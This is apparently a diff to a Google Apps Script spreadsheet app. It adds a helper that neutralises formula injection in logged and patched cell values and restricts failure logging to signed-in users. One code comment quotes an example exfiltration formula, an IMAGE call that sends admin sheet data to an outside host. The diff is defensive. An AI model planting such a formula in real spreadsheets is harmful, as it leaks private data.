@@ -177,6 +177,18 @@ function doGet() {
 /**
  * ฟังก์ชันกลางสำหรับบันทึก Log กิจกรรมลงชีต System_Logs
  */
+/**
+ * Store user-supplied text as plain text. A string starting with = + - @ would otherwise be
+ * parsed as a formula by appendRow/setValue (e.g. =IMAGE("https://x/?"&Admin_Users!B2)),
+ * which could leak sheet data. Numbers and booleans pass through unchanged.
+ */
+function sheetText_(value, maxLength) {
+  if (value === null || value === undefined) return '';
+  if (typeof value !== 'string') return value;
+  var text = maxLength && value.length > maxLength ? value.substring(0, maxLength) : value;
+  return /^[=+\-@\t\r]/.test(text) ? "'" + text : text;
+}
+
 function logSystemData_(action, username, sheetTarget, details, status) {
   try {
     var ss = openAppSpreadsheet_();
@@ -199,11 +211,11 @@ function logSystemData_(action, username, sheetTarget, details, status) {
     );
     logSheet.appendRow([
       nowStr,
-      username || 'System',
-      action,
-      sheetTarget || '-',
-      details || '-',
-      status || 'SUCCESS'
+      sheetText_(String(username || 'System'), 200),
+      sheetText_(String(action || ''), 100),
+      sheetText_(String(sheetTarget || '-'), 200),
+      sheetText_(String(details || '-'), 2000),
+      sheetText_(String(status || 'SUCCESS'), 30)
     ]);
     return true;
   } catch (e) {
@@ -3365,10 +3377,11 @@ function saveDailyData(payload, sessionToken) {
 }
 function saveDailyDataImpl_(payload, sessionToken) {
   var lock,
-    locked = false;
+    locked = false,
+    sessionUser = null;
   payload = payload || {};
   try {
-    var sessionUser = requireDailyEntryAdmin_(sessionToken);
+    sessionUser = requireDailyEntryAdmin_(sessionToken);
     requireMCPage_(sessionToken, 'form');
     lock = LockService.getScriptLock();
     if (!lock.tryLock(10000)) throw Error('มีผู้ใช้งานกำลังบันทึก กรุณาลองใหม่');
@@ -3545,13 +3558,16 @@ function saveDailyDataImpl_(payload, sessionToken) {
       revenuePending: true
     };
   } catch (err) {
-    logSystemData_(
-      'SAVE_DAILY_DIAMOND',
-      payload.mcName || 'MC',
-      targetSheetName || '-',
-      'เกิดข้อผิดพลาด: ' + err.toString(),
-      'FAILED'
-    );
+    // Log failures only for signed-in users, under their account name (not text sent by the page).
+    if (sessionUser) {
+      logSystemData_(
+        'SAVE_DAILY_DIAMOND',
+        sessionUser.name || sessionUser.username,
+        targetSheetName || '-',
+        'เกิดข้อผิดพลาด: ' + err.toString(),
+        'FAILED'
+      );
+    }
     return { success: false, message: 'เกิดข้อผิดพลาดในการบันทึก: ' + err.toString() };
   } finally {
     if (locked) lock.releaseLock();
@@ -5059,10 +5075,10 @@ function logSubmissionRecord_(ss, sheetName, dateNum, teamName, mcName, totalDia
     );
     logSheet.appendRow([
       nowStr,
-      sheetName,
-      dateNum,
-      teamName,
-      mcName,
+      sheetText_(sheetName, 200),
+      sheetText_(dateNum, 10),
+      sheetText_(teamName, 200),
+      sheetText_(mcName, 200),
       totalDiamonds,
       'ส่งยอดเรียบร้อย'
     ]);
@@ -10276,14 +10292,12 @@ function appPatchCells_(sheet, patches, snapshot) {
     return row.map(function (value, j) {
       return formulas && formulas[i] && formulas[i][j]
         ? formulas[i][j]
-        : typeof value === 'string' && value.charAt(0) === '='
-          ? "'" + value
-          : value;
+        : sheetText_(value);
     });
   });
   patches.forEach(function (p) {
     rows[p.row - top][p.col - left] =
-      typeof p.value === 'string' && p.value.charAt(0) === '=' ? "'" + p.value : p.value;
+      sheetText_(p.value);
   });
   range.setValues(rows);
   return patches.length;
